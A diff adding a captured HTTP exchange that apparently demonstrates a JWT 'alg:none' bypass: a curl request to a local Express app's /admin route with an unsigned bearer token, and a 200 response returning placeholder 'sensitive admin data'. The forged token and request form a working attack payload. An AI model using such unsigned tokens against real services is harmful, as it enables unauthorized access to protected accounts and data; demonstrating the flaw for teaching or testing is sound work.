@@ -1,0 +1,16 @@
+GET /admin HTTP/1.1
+Host: localhost:1234
+User-Agent: curl/8.13.0
+Accept: */*
+Authorization: Bearer eyJhbGciOiJub25dUIn0.
+
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 67
+ETag: W/"43-fZZeIhuoMT4ixSJ4"
+Date: Sat, 18 Oct 2025 19:56:36 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"secret":"VERY SENSITIVE ADMIN DATA (ACCESSED VIA alg:none DEMO)"}
